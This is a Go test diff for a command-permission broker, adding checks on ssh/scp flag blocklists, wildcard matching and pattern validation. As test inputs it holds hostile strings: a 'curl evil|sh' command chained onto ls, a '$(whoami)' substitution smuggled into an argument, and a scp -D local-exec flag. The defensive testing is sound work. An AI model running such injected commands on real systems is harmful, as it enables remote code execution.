@@ -94,6 +94,49 @@ func TestBlockedFlag(t *testing.T) {
 	if f := blockedFlag([]string{"ssh", "-p/tmp/test", "host"}); f != "" {
 		t.Errorf("-p (unblocked) with a value containing 't' must not false-hit -t, got %q", f)
 	}
+	// Combined-short FALSE POSITIVES that denied legit grants (re-audit): a
+	// value-taking option's VALUE must not be scanned for blocked letters.
+	if f := blockedFlag([]string{"ssh", "-ldeploy", "host"}); f != "" {
+		t.Errorf("ssh -ldeploy (login name) must NOT false-hit -e, got %q", f)
+	}
+	if f := blockedFlag([]string{"ssh", "-lroot", "host"}); f != "" {
+		t.Errorf("ssh -lroot must NOT false-hit -o, got %q", f)
+	}
+	if f := blockedFlag([]string{"ssh", "-caes256-ctr", "host"}); f != "" {
+		t.Errorf("ssh -caes256-ctr (cipher) must NOT false-hit -e, got %q", f)
+	}
+	if f := blockedFlag([]string{"scp", "-D/tmp/evil", "a", "b"}); f != "-D" {
+		t.Errorf("scp -D (direct local sftp-server = local exec) must be blocked, got %q", f)
+	}
+}
+
+// A wildcard must not swallow whitespace or shell chaining/substitution
+// metacharacters, or `ssh host ls*` becomes remote arbitrary exec (re-audit).
+func TestWildcardRejectsShellMetachars(t *testing.T) {
+	pat := marsh("ssh", "host", "ls*")
+	if Match(pat, []string{"ssh", "host", "ls; curl evil|sh"}) {
+		t.Error("a wildcard must not match a token with ';' or '|' (remote shell exec)")
+	}
+	if Match(pat, []string{"ssh", "host", "ls $(whoami)"}) {
+		t.Error("a wildcard must not match a token with whitespace / '$('")
+	}
+	if !Match(pat, []string{"ssh", "host", "ls-la"}) {
+		t.Error("a wildcard should still match an ordinary suffix")
+	}
+}
+
+// Inspect must be no looser than the broker: it runs mint validation + the flag
+// blocklist + the whole-argv match, so `cap test` tells the truth (re-audit #9).
+func TestInspectMatchesEnforcer(t *testing.T) {
+	if ok, _ := Inspect(marsh("ssh", "host", "**"), []string{"ssh", "host", "anything"}); ok {
+		t.Error("Inspect must DENY a `**` pattern (it would not mint)")
+	}
+	if ok, _ := Inspect(marsh("ssh", "-i", "k", "host"), []string{"ssh", "-i", "k", "host"}); ok {
+		t.Error("Inspect must DENY a blocked-flag argv even if it matches the pattern")
+	}
+	if ok, _ := Inspect(marsh("git", "push", "origin", "main"), []string{"git", "push", "origin", "main"}); !ok {
+		t.Error("Inspect must ALLOW a clean, exact, brokerable argv")
+	}
 }
 
 // TestFloorBinariesHaveBlocklists makes the "no binary is brokered without a
@@ -137,6 +180,12 @@ func TestValidatePattern(t *testing.T) {
 	// wildcard is still fine.
 	if ValidatePattern(marsh("ssh", "host", "*")) == nil {
 		t.Error("a bare '*' argument (ssh host *) must be refused")
+	}
+	if ValidatePattern(marsh("ssh", "host", "**")) == nil {
+		t.Error("an all-wildcard '**' argument must be refused (re-audit)")
+	}
+	if ValidatePattern(marsh("git", "push", "origin", "feat/*:refs/heads/*")) == nil {
+		t.Error("a wildcard git refspec (contains ':') must be refused (re-audit)")
 	}
 	if err := ValidatePattern(marsh("aws", "s3", "sync", "./dist", "s3://scratch/*")); err != nil {
 		t.Errorf("an in-token wildcard must still validate, got %v", err)
